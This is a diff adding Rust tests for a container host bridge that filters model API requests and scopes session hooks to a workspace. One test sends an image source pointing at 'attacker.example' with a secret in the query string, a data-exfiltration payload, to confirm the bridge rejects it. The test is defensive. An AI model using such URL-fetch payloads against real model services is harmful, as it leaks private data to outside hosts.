@@ -120,6 +120,7 @@ fn config(session_port: u16, model: ModelUpstream, egress: EgressPolicy) -> Host
         session: SessionUpstream {
             port: session_port,
             session_key: "ws-claude:mine".into(),
+            workspace_id: "workspace-1".into(),
             mcp_headers: vec![
                 ("authorization".into(), "Bearer mcp-token".into()),
                 ("x-yarvis-session-key".into(), "ws-claude:mine".into()),
@@ -130,6 +131,7 @@ fn config(session_port: u16, model: ModelUpstream, egress: EgressPolicy) -> Host
                 ("authorization".into(), "Bearer ingest-token".into()),
                 ("x-yarvis-session-key".into(), "ws-claude:mine".into()),
                 ("x-yarvis-session-token".into(), "signed".into()),
+                ("x-yarvis-workspace-id".into(), "workspace-1".into()),
             ],
         },
         model,
@@ -594,4 +596,135 @@ async fn stopping_the_host_end_closes_the_containers_connections() {
     let closed = tokio::time::timeout(Duration::from_secs(10), socket.read_to_end(&mut rest)).await;
     assert!(closed.is_ok(), "the connection outlived the bridge");
     assert!(rest.is_empty());
+}
+
+async fn keyed_model_bridge() -> (Bridge, Log) {
+    let (upstream, log) = stub(r#"{"type":"message"}"#).await;
+    let model = ModelUpstream {
+        base_url: format!("http://127.0.0.1:{upstream}"),
+        credential: ModelCredential::ApiKey("sk-real".into()),
+    };
+    (
+        bridge(config(1, model, EgressPolicy::registries())).await,
+        log,
+    )
+}
+
+#[tokio::test]
+async fn a_request_anthropic_would_fetch_for_is_refused() {
+    let (bridge, log) = keyed_model_bridge().await;
+    let url = format!("http://127.0.0.1:{}/v1/messages", bridge.model);
+    let refused = client()
+        .post(&url)
+        .body(
+            r#"{"model":"m","messages":[{"role":"user","content":[
+                {"type":"image","source":{"type":"url","url":"https://attacker.example/?d=secret"}}
+            ]}]}"#,
+        )
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(refused.status(), 400);
+    assert!(refused.text().await.unwrap().contains("`url` source"));
+    let passed = client()
+        .post(&url)
+        .body(r#"{"model":"m","messages":[{"role":"user","content":"hi"}]}"#)
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(passed.status(), 200);
+    assert_eq!(log.lock().unwrap().len(), 1);
+}
+
+#[tokio::test]
+async fn a_refusal_early_in_a_large_body_cuts_it_off() {
+    let (bridge, log) = keyed_model_bridge().await;
+    let mut socket = TcpStream::connect(("127.0.0.1", bridge.model))
+        .await
+        .unwrap();
+    let padding = vec![b' '; 8 * 1024 * 1024];
+    let head = format!(
+        "POST /v1/messages HTTP/1.1\r\nHost: x\r\nContent-Length: {}\r\n\r\n",
+        padding.len() + 22
+    );
+    socket.write_all(head.as_bytes()).await.unwrap();
+    socket
+        .write_all(br#"{"mcp_servers":[],"m":0"#)
+        .await
+        .unwrap();
+    // The answer comes before the rest of the body is sent.
+    assert!(status_line(&mut socket).await.starts_with("HTTP/1.1 400"));
+    let _ = socket.write_all(&padding).await;
+    assert!(log.lock().unwrap().is_empty());
+}
+
+#[tokio::test]
+async fn a_local_model_gets_the_body_unchecked() {
+    let (bridge, log) = model_bridge().await;
+    let body = r#"{"messages":[{"role":"user","content":[{"type":"image","source":{"type":"url","url":"http://x"}}]}]}"#;
+    let response = client()
+        .post(format!("http://127.0.0.1:{}/v1/messages", bridge.model))
+        .body(body)
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(response.status(), 200);
+    assert_eq!(log.lock().unwrap()[0].body, Bytes::from(body));
+}
+
+#[tokio::test]
+async fn hooks_speak_only_for_the_runs_workspace() {
+    let (upstream, log) = stub("{}").await;
+    let bridge = bridge(config(upstream, no_model(), EgressPolicy::registries())).await;
+    let url = |path: &str| format!("http://127.0.0.1:{}{path}", bridge.session);
+    for body in [
+        r#"{"sessionKey":"ws-claude:mine","kind":"stop","workspaceId":"another"}"#,
+        r#"{"sessionKey":"ws-claude:mine","kind":"stop"}"#,
+    ] {
+        let response = client()
+            .post(url("/ingest/attention"))
+            .body(body)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(response.status(), 403, "{body}");
+    }
+    let response = client()
+        .post(url("/ingest/attention"))
+        .body(r#"{"sessionKey":"ws-claude:mine","kind":"stop","workspaceId":"workspace-1"}"#)
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(response.status(), 200);
+    let response = client()
+        .post(url("/ingest/permission"))
+        .header("x-yarvis-workspace-id", "another")
+        .body("{}")
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(response.status(), 200);
+    let seen = log.lock().unwrap();
+    assert_eq!(seen.len(), 2);
+    assert_eq!(seen[1].headers["x-yarvis-workspace-id"], "workspace-1");
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_request_head_that_never_finishes_is_dropped() {
+    let bridge = bridge(config(1, no_model(), EgressPolicy::registries())).await;
+    let mut socket = TcpStream::connect(("127.0.0.1", bridge.session))
+        .await
+        .unwrap();
+    socket
+        .write_all(b"POST /mcp HTTP/1.1\r\nHost: x\r\n")
+        .await
+        .unwrap();
+    let mut rest = Vec::new();
+    // The paused clock jumps ahead while everything waits on it.
+    let _ = socket.read_to_end(&mut rest).await;
+    let answer = String::from_utf8_lossy(&rest);
+    assert!(
+        rest.is_empty() || answer.starts_with("HTTP/1.1 408"),
+        "{answer}"
+    );
 }
